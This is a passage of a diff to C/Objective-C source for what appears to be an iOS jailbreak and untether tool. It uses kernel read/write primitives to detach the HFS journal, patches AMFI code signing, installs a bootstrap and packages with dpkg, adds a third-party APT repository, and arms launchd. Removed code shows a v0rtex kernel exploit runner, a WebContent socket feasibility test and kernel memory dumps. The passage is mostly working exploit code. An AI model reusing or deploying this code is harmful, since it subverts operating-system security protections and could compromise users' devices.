     if ((sig & 0xffffu) != 0x482bu || J < 0x80000000u)
         return tf_fail(-7, "hfs-validate");
+    tf_mark("mount", "post");
 
+    tf_mark("kexec", "pre");
     r = kx_init(tp, kb);
     if (r != 0) return tf_fail(r, "kexec");
     uint32_t ks = kslide_of(kb);
     r = tf_ensure_writer(tp, hfsmp, ks);
-    if (r != 0) { kx_term(); return tf_fail(r, "writer-open"); }
+    if (r != 0) return tf_fail(r, "writer-open");
+    tf_mark("kexec", "post");
     tf_mlog("phase mount: rw with writer open");
 
-    /* Report 152's open question, answered in one landing: do journal-area
-       and device reads (blockmap + strategy) work at all after the upgrade?
-       Read-only probes; the canary below still gates all heavy work. */
-    if (shim_init(tp, kb) != 0)
-        tf_mlog("shim: unavailable; probes skipped (canary still gates)");
-    if (g_shim_ok)
-        tf_probe_journal(tp, ks, hfsmp, mp, "pre-canary");
+    /* Detach the structurally dead journal for this boot (report 156):
+       end_transaction fails blockmapping through the journal-file VNOPs
+       before any I/O, so every journal commit is doomed.  hfsmp->jnl = 0
+       and MNT_JOURNALED cleared make every journal call in the HFS source
+       take its `if (hfsmp->jnl)` no-journal branch, and hfs_start_transaction
+       has a working no-journal path.  Commits below then go unjournaled. */
+    tf_mark("journal", "pre");
+    {
+        uint32_t mf0 = 0, mf1 = 0;
+        kvread32(tp, mp + 0x38, &mf0);
+        int wj = kvwrite32(tp, hfsmp + 0x3bc, 0);
+        int wf = kvwrite32(tp, mp + 0x38, mf0 & ~0x00800000u);
+        uint32_t J1 = 0;
+        kvread32(tp, hfsmp + 0x3bc, &J1);
+        kvread32(tp, mp + 0x38, &mf1);
+        char l[220];
+        snprintf(l, sizeof l,
+                 "journal detach: wjnl=%d wflag=%d jnl 0x%x->0x%x mnt_flag 0x%08x->0x%08x",
+                 wj, wf, J, J1, mf0, mf1);
+        tf_mlog(l);
+        if (wj != 0 || wf != 0 || J1 >= 0x80000000u)
+            return tf_fail(-8, "journal-detach");
+    }
+    tf_mark("journal", "post");
 
-    /* The canary is the gate for all heavy rootfs work.  It must create a
-       fresh catalog transaction, fsync its data, commit the journal with wait
-       and full-cache-flush, persist the dirty volume header, and leave no
-       invalid/abort/error state. */
+    /* The canary is the gate for all heavy rootfs work and must run BEFORE
+       the shim and the journal probes (report 156): the shim may panic on
+       an XN kernel heap and must not burn a landing first.  It creates a
+       fresh transaction, fsyncs its data, commits, persists the dirty
+       volume header, and leaves no invalid/abort/error state. */
+    tf_mark("canary", "pre");
     unlink("/usr/.tessera-canary");
     r = tf_write_file("/usr/.tessera-canary", "tessera-canary\n", 15, 0644);
     {
@@ -1810,9 +1436,20 @@ int tessera_run(unsigned char *data, unsigned len)
         tf_mlog(l);
     }
     if (r == 0) r = tf_commit(tp, hfsmp, ks, "canary", 1);
-    if (r != 0) { kx_term(); return tf_fail(r, "canary"); }
+    if (r != 0) {
+        /* Diagnostics only on canary failure: the shim is not trusted
+           before the canary proves the volume accepts durable writes. */
+        if (shim_init(tp, kb) != 0)
+            tf_mlog("shim: unavailable (post-canary diagnostic)");
+        if (g_shim_ok)
+            tf_probe_journal(tp, ks, hfsmp, mp, "post-canary");
+        journal_log(tp, hfsmp, "canary-fail");
+        return tf_fail(r, "canary");
+    }
+    tf_mark("canary", "post");
     tf_mlog("phase canary: committed healthy");
 
+    tf_mark("procyon-data", "pre");
     int ue0 = g_untar_errors, uf0 = g_untar_fsync_errors;
     g_untar_skip_danger = 1;
     g_untar_skip_boot_links = 1;
@@ -1822,14 +1459,16 @@ int tessera_run(unsigned char *data, unsigned len)
     tf_extract_log("procyon-data", r, ue0, uf0);
     if (r != 0 || g_untar_errors != ue0 || g_untar_fsync_errors != uf0 ||
         !tf_validate_procyon_data()) {
-        kx_term(); return tf_fail(-20, "procyon-data");
+        return tf_fail(-20, "procyon-data");
     }
     r = tf_commit(tp, hfsmp, ks, "procyon-data", 0);
-    if (r != 0) { kx_term(); return tf_fail(r, "procyon-data-commit"); }
+    if (r != 0) return tf_fail(r, "procyon-data-commit");
+    tf_mark("procyon-data", "post");
     tf_mlog("phase procyon-data: backing files committed; boot links untouched");
 
     /* Only now replace the two boot-facing links.  A failure before this
        point leaves the stock Wi-Fi firmware loader in place. */
+    tf_mark("procyon-links", "pre");
     ue0 = g_untar_errors; uf0 = g_untar_fsync_errors;
     g_untar_only_boot_links = 1;
     r = extract_tgz(st.procyon, "/");
@@ -1837,30 +1476,35 @@ int tessera_run(unsigned char *data, unsigned len)
     tf_extract_log("procyon-links", r, ue0, uf0);
     if (r != 0 || g_untar_errors != ue0 || g_untar_fsync_errors != uf0 ||
         !tf_validate_procyon()) {
-        kx_term(); return tf_fail(-21, "procyon-links");
+        return tf_fail(-21, "procyon-links");
     }
     r = tf_commit(tp, hfsmp, ks, "procyon-links", 0);
-    if (r != 0) { kx_term(); return tf_fail(r, "procyon-links-commit"); }
+    if (r != 0) return tf_fail(r, "procyon-links-commit");
+    tf_mark("procyon-links", "post");
     tf_mlog("phase procyon-links: untether boot links committed");
 
+    tf_mark("bootstrap", "pre");
     ue0 = g_untar_errors; uf0 = g_untar_fsync_errors;
     r = extract_tgz(st.stage0, "/");
     tf_extract_log("bootstrap", r, ue0, uf0);
     if (r != 0 || g_untar_errors != ue0 || g_untar_fsync_errors != uf0 ||
         access("/usr/bin/dpkg", X_OK) != 0) {
-        kx_term(); return tf_fail(-22, "bootstrap");
+        return tf_fail(-22, "bootstrap");
     }
     r = tf_commit(tp, hfsmp, ks, "bootstrap", 0);
-    if (r != 0) { kx_term(); return tf_fail(r, "bootstrap-commit"); }
+    if (r != 0) return tf_fail(r, "bootstrap-commit");
+    tf_mark("bootstrap", "post");
     tf_mlog("phase bootstrap: committed");
 
+    tf_mark("amfi", "pre");
     r = apply_amfi_patches(tp, kb);
     {
         char l[100];
         snprintf(l, sizeof l, "phase amfi: patch_errors=%d", r);
         tf_mlog(l);
     }
-    if (r != 0) { kx_term(); return tf_fail(-23, "amfi"); }
+    if (r != 0) return tf_fail(-23, "amfi");
+    tf_mark("amfi", "post");
     char *argv[TF_MAX_DEBS + 7];
     int ac = 0;
     argv[ac++] = "/usr/bin/dpkg";
@@ -1870,6 +1514,7 @@ int tessera_run(unsigned char *data, unsigned len)
     argv[ac++] = "--force-depends";
     for (int i = 0; i < st.ndebs; i++) argv[ac++] = st.debs[i];
     argv[ac] = NULL;
+    tf_mark("dpkg", "pre");
     tf_mlog("phase dpkg: installing APT and Breakfast packages");
     r = run(argv, "/var/mobile/Media/tessera-install.log");
     {
@@ -1877,20 +1522,24 @@ int tessera_run(unsigned char *data, unsigned len)
         snprintf(l, sizeof l, "phase dpkg: exit=%d", r);
         tf_mlog(l);
     }
-    if (r != 0) { kx_term(); return tf_fail(r, "dpkg"); }
+    if (r != 0) return tf_fail(r, "dpkg");
+    tf_mark("dpkg", "post");
+    tf_mark("packages", "pre");
     mkdir("/etc/apt", 0755);
     mkdir("/etc/apt/sources.list.d", 0755);
     static const char repo[] = "deb http://apps.nnx.fyi/repo/ ./\n";
     r = tf_write_file("/etc/apt/sources.list.d/breakfast.list", repo, sizeof repo - 1, 0644);
     if (r != 0 || access("/usr/bin/apt-get", X_OK) != 0 ||
         access("/Applications/Breakfast.app/Breakfast", X_OK) != 0) {
-        kx_term(); return tf_fail(-24, "packages");
+        return tf_fail(-24, "packages");
     }
     r = tf_commit(tp, hfsmp, ks, "packages", 0);
-    if (r != 0) { kx_term(); return tf_fail(r, "packages-commit"); }
+    if (r != 0) return tf_fail(r, "packages-commit");
+    tf_mark("packages", "post");
     tf_mlog("phase packages: APT and Breakfast committed");
 
     /* Arm launchd only after every executable and package is in place. */
+    tf_mark("activation", "pre");
     ue0 = g_untar_errors; uf0 = g_untar_fsync_errors;
     g_untar_only_danger = 1;
     r = extract_tgz(st.procyon, "/");
@@ -1905,123 +1554,28 @@ int tessera_run(unsigned char *data, unsigned len)
     if (dfd >= 0) close(dfd);
     if (r != 0 || g_untar_errors != ue0 || g_untar_fsync_errors != uf0 ||
         stat("/var/db/com.apple.xpc.launchd/disabled.plist", &ds) != 0 || ds.st_uid != 0) {
-        kx_term(); return tf_fail(-25, "activation-plist");
+        return tf_fail(-25, "activation-plist");
     }
     unlink("/usr/.tessera-canary");
     r = tf_commit(tp, hfsmp, ks, "activation", 1);
-    if (r != 0) { kx_term(); return tf_fail(r, "activation-commit"); }
+    if (r != 0) return tf_fail(r, "activation-commit");
+    tf_mark("activation", "post");
     tf_mlog("phase activation: launchd plist committed");
 
     if (!tf_validate_procyon() || access("/usr/bin/apt-get", X_OK) != 0 ||
         access("/Applications/Breakfast.app/Breakfast", X_OK) != 0)
-        { kx_term(); return tf_fail(-26, "final-verify"); }
+        return tf_fail(-26, "final-verify");
     vh_disk_log("complete");
     journal_log(tp, hfsmp, "complete");
+    tf_mark("complete", "post");
     tf_mlog("phase complete: install durable; reboot RB_NOSYNC");
+    tf_mark("reboot", "pre");
     kx_term();
     sleep(1);
     reboot(4);
     return tf_fail(-27, "reboot-returned");
 }
 
-/* Safe extraction diagnostic: skip ./var, log each failure, clean reboot */
-/* Read-only verify: did the untether install and take over? */
-/* sock_port feasibility: WebContent must be able to create an AF_INET6
-   socket and set its IPv6 options.  No kernel exploit here. */
-__attribute__((visibility("default")))
-int tessera_socktest(void)
-{
-    errno = 0;
-    int s = socket(AF_INET6, SOCK_STREAM, IPPROTO_TCP);
-    int e1 = errno;
-    NSLog(@"TESSERA-SOCKTEST socket=%d errno=%d", s, e1);
-    if (s < 0) return 0x50;
-    struct so_np_extensions sonpx;
-    sonpx.npx_flags = SONPX_SETOPTSHUT;
-    sonpx.npx_mask = SONPX_SETOPTSHUT;
-    errno = 0;
-    int r2 = setsockopt(s, SOL_SOCKET, SO_NP_EXTENSIONS, &sonpx, sizeof sonpx);
-    int e2 = errno;
-    int minmtu = -1;
-    errno = 0;
-    int r3 = setsockopt(s, IPPROTO_IPV6, 42 /* IPV6_USE_MIN_MTU */, &minmtu, sizeof minmtu);
-    int e3 = errno;
-    errno = 0;
-    int r4 = disconnectx(s, 0, 0);
-    int e4 = errno;
-    NSLog(@"TESSERA-SOCKTEST np=%d/%d mtu=%d/%d disc=%d/%d", r2, e2, r3, e3, r4, e4);
-    close(s);
-    return 0x51;
-}
-
-__attribute__((visibility("default")))
-int run_v0rtex_payload(unsigned char *data, unsigned len)
-{
-    g_data = data;
-    g_len = len;
-    offsets_t *off = get_offsets();
-    if (!off) { NSLog(@"V0RTEX-NOOFF"); return -1; }
-    NSLog(@"V0RTEX-START base=0x%x payload=%u ver=%s", (unsigned)off->base, len, off->version);
-    NSLog(@"V0RTEX enter kbase=0x%x", (unsigned)off->base);
-    kern_return_t kr = KERN_FAILURE;
-    for (int attempt = 1; attempt <= 5; attempt++) {
-        NSLog(@"V0RTEX attempt %d", attempt);
-        kr = v0rtex(off, v0_cb, NULL);
-        NSLog(@"V0RTEX attempt %d kr=%d", attempt, (int)kr);
-        if (kr == KERN_SUCCESS) break;
-        usleep(200000);
-    }
-    NSLog(@"V0RTEX-DONE kr=%d", (int)kr);
-    return (int)kr;
-}
-
-/* Mapper self-test: exercises the relocated image, its binds and file I/O
-   without touching the kernel.  Writes a marker in TMPDIR so the host can
-   confirm the mapped dylib really ran. */
-__attribute__((visibility("default")))
-int tessera_map_test(void)
-{
-    const char *tmp = getenv("TMPDIR");
-    if (!tmp) tmp = "/tmp/";
-    char path[512];
-    snprintf(path, sizeof path, "%stessera-map.log", tmp);
-    char line[160];
-    int n = snprintf(line, sizeof line, "MAP-ENTRY ok uid=%d euid=%d tmpdir=%s\n",
-                     getuid(), geteuid(), tmp);
-    int fd = open(path, O_CREAT | O_WRONLY | O_APPEND, 0644);
-    if (fd >= 0) { (void)!write(fd, line, (size_t)n); close(fd); }
-    NSLog(@"TESSERA-MAP-ENTRY ok uid=%d euid=%d n=%d fd=%d", getuid(), geteuid(), n, fd);
-    return 0x5E55E4A;
-}
-
-/* Remount diagnostics, run through the JIT mapper. */
-__attribute__((visibility("default")))
-int tessera_remount_test(void)
-{
-    struct statfs fs;
-    int r1 = statfs("/", &fs);
-    int e1 = errno;
-    NSLog(@"RM statfs r=%d errno=%d flags=0x%x type=%s dir=%s",
-          r1, e1, fs.f_flags, fs.f_fstypename, fs.f_mntonname);
-
-    struct statfs a;
-    memcpy(&a, &fs, sizeof a);
-    a.f_flags &= ~MNT_RDONLY;
-    errno = 0;
-    int r2 = mount(a.f_fstypename, a.f_mntonname, MNT_UPDATE, &a);
-    int e2 = errno;
-    NSLog(@"RM mount(type,dir) r=%d errno=%d", r2, e2);
-
-    errno = 0;
-    int r3 = mount("hfs", "/", MNT_UPDATE, &a);
-    int e3 = errno;
-    NSLog(@"RM mount(hfs,/) r=%d errno=%d", r3, e3);
-
-    struct statfs b;
-    if (statfs("/", &b) == 0)
-        NSLog(@"RM after flags=0x%x ro=%d", b.f_flags, !!(b.f_flags & MNT_RDONLY));
-    return 0x524d;
-}
 
 /* ---- Stage 2: the untether has patched AMFI, so unsigned exec works.
    Download the bootstrap natively, install it with dpkg, point APT at the
@@ -2045,90 +1599,5 @@ static int tf_download(const char *url, const char *path)
     }
 }
 
-/* Read-only probe: dump the bytes around procyon's mount_patch site so the
-   patch can be verified against the real kernel without mounting anything. */
-/* Dump the kernel image (physical 0x80001000..+8 MB) to the media partition so
-   the mount/HFS code can be disassembled offline instead of guessed at. */
-/* Minimal test: is a rootfs write durable once HFS_READ_ONLY is cleared?
-   No payload needed, so the JS heap stays small and the groom is reliable. */
-/* The production path keeps MNT_RDONLY and MNT_ROOTFS intact for mount_common;
-   only the typename-upgrade prohibition is temporarily removed. */
-
-/* Read-only dump of the kernel image (physical 0x80001000, 24 MB) so the HFS
-   vfsops table and hfs_sync can be disassembled offline. */
 __attribute__((visibility("default")))
 void phys_log(const char *m) { (void)m; }
-extern int phys_map(uint32_t pa, uint32_t size, vm_prot_t prot, mach_vm_address_t *out);
-
-int tessera_dump(unsigned char *data, unsigned len)
-{
-    g_data = data; g_len = len;
-    uint32_t kb = 0, mp = 0;
-    mach_port_t tp = tf_root(&kb, &mp);
-    if (tp == MACH_PORT_NULL) return -1;
-    tf_mlog("dump2-enter");
-    int fd = open("/var/mobile/Media/kc2.bin", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    if (fd < 0) { tf_mlog("dump2: open failed"); sync(); sleep(1); reboot(0); while (1) sleep(1); }
-    uint32_t base = 0x80001000u, chunk = 0x100000u, total = 0x1800000u;
-    for (uint32_t off = 0; off < total; off += chunk) {
-        mach_vm_address_t a = 0;
-        if (phys_map(base + off, chunk, VM_PROT_READ, &a) != 0) {
-            char l[80]; snprintf(l, sizeof l, "dump2: map fail 0x%x", base + off); tf_mlog(l);
-            break;
-        }
-        (void)!write(fd, (void *)(uintptr_t)a, chunk);
-    }
-    fsync(fd); close(fd);
-    tf_mlog("dump2: done");
-    sync(); sleep(1); reboot(0);
-    while (1) sleep(1);
-    return 0;
-}
-
-/* Locate HFS's vfs_sync through the vfstable we found in the dump and write
-   its first 2 KB to the media partition for offline disassembly. */
-__attribute__((visibility("default")))
-int tessera_syncdump(unsigned char *data, unsigned len)
-{
-    g_data = data; g_len = len;
-    uint32_t kb = 0, mp = 0;
-    mach_port_t tp = tf_root(&kb, &mp);
-    if (tp == MACH_PORT_NULL) return -1;
-    char l[160];
-    uint32_t vftab = kb + 0x3e9c6c;      /* vfstable of "hfs" (static 0x803eac6c) */
-    uint32_t vfsops = 0, name = 0;
-    kvread32(tp, vftab, &vfsops);
-    kvread32(tp, vftab + 4, &name);
-    snprintf(l, sizeof l, "sd vfstable=0x%x vfsops=0x%x name=0x%x", vftab, vfsops, name);
-    tf_mlog(l);
-    uint32_t ops[16];
-    for (int i = 0; i < 16; i++) { ops[i] = 0; kvread32(tp, vfsops + i*4, &ops[i]); }
-    for (int i = 0; i < 16; i++) {
-        snprintf(l, sizeof l, "sd ops[%d]=0x%08x", i, ops[i]);
-        tf_mlog(l);
-    }
-    /* vfs_sync is index 6 in struct vfsops */
-    uint32_t vsync = ops[6];
-    snprintf(l, sizeof l, "sd sync=0x%08x", vsync);
-    tf_mlog(l);
-    if (vsync > kb && vsync < 0xf0000000u) {
-        int fd = open("/var/mobile/Media/sync.bin", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-        if (fd >= 0) {
-            unsigned char buf[64];
-            for (uint32_t off = 0; off < 0x800; off += 64) {
-                for (int i = 0; i < 64; i += 4) {
-                    uint32_t w = 0;
-                    kvread32(tp, (vsync & ~1u) + off + i, &w);
-                    buf[i] = w & 0xff; buf[i+1] = (w >> 8) & 0xff;
-                    buf[i+2] = (w >> 16) & 0xff; buf[i+3] = (w >> 24) & 0xff;
-                }
-                (void)!write(fd, buf, 64);
-            }
-            fsync(fd); close(fd);
-            tf_mlog("sd wrote sync.bin");
-        } else tf_mlog("sd open failed");
-    }
-    sync(); sleep(1); reboot(0);
-    while (1) sleep(1);
-    return 0;
-}
